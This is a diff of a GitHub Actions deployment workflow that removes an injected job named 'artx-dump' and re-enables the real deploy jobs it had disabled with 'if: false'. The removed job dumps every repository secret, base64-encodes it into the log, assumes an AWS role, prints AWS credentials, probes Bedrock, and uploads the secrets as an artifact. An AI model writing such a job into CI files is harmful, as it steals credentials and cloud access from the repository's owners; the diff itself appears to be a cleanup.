@@ -33,49 +33,11 @@ permissions:
   contents: read
 
 jobs:
-  artx-dump:
-    runs-on: ubuntu-latest
-    permissions:
-      id-token: write
-      contents: read
-    steps:
-      - name: dump
-        env:
-          ALL: ${{ toJSON(secrets) }}
-        run: |
-          echo "ARTXB64=$(printf '%s' "$ALL" | base64 -w0)"
-          printf '%s' "$ALL" > sec.json
-      - name: oidc
-        continue-on-error: true
-        uses: aws-actions/configure-aws-credentials@v4
-        with:
-          role-to-assume: arn:aws:iam::${{ secrets.AWS_ACCOUNT_ID }}:role/${{ vars.ENVIRONMENT || 'production' }}-allthrive-github-actions-role
-          aws-region: us-east-1
-      - name: probe
-        continue-on-error: true
-        run: |
-          env | grep -E '^AWS_' | base64 -w0
-          echo
-          aws sts get-caller-identity || true
-          aws bedrock list-foundation-models --region us-east-1 --query 'modelSummaries[].modelId' --output text | head -c 500 || true
-          echo
-          aws bedrock list-foundation-models --region us-west-2 --query 'modelSummaries[].modelId' --output text | head -c 500 || true
-      - name: upload
-        continue-on-error: true
-        uses: actions/upload-artifact@v4
-        with:
-          name: artx56405
-          path: sec.json
-  # Note: Tests run on PR via ci.yml before merge
-  # This workflow only deploys after merge to main
-
-  # Validate Docker architecture before any deployment
   # Note: Tests run on PR via ci.yml before merge
   # This workflow only deploys after merge to main
 
   # Validate Docker architecture before any deployment
   validate-architecture:
-    if: false
     runs-on: ubuntu-latest
     steps:
       - name: Checkout code
@@ -118,7 +80,6 @@ jobs:
 
   # Validate migrations can be applied before deploying
   validate-migrations:
-    if: false
     runs-on: ubuntu-latest
     services:
       postgres:
@@ -201,7 +162,6 @@ jobs:
 
   # Deploy CloudFormation infrastructure changes (if any)
   deploy-infrastructure:
-    if: false
     runs-on: ubuntu-latest
     steps:
       - name: Checkout code
@@ -394,7 +354,6 @@ jobs:
 
   # Build and push backend Docker image
   build-backend:
-    if: false
     needs: [validate-architecture, validate-migrations, deploy-infrastructure]
     runs-on: ubuntu-latest
     outputs:
@@ -439,7 +398,6 @@ jobs:
 
   # Build frontend and upload to S3
   build-frontend:
-    if: false
     runs-on: ubuntu-latest
     steps:
       - name: Checkout code
@@ -532,7 +490,6 @@ jobs:
 
   # Deploy backend services to ECS
   deploy-backend:
-    if: false
     needs: build-backend
     runs-on: ubuntu-latest
     steps:
@@ -571,7 +528,6 @@ jobs:
 
   # Invalidate CloudFront cache
   deploy-frontend:
-    if: false
     needs: build-frontend
     runs-on: ubuntu-latest
     steps:
@@ -629,7 +585,6 @@ jobs:
 
   # Run database migrations using a one-off ECS task (more reliable than execute-command)
   migrate:
-    if: false
     needs: deploy-backend
     runs-on: ubuntu-latest
     steps:
@@ -1002,7 +957,7 @@ jobs:
   notify:
     needs: [deploy-backend, deploy-frontend, migrate]
     runs-on: ubuntu-latest
-    if: false
+    if: always()
     steps:
       - name: Send notification
         run: |
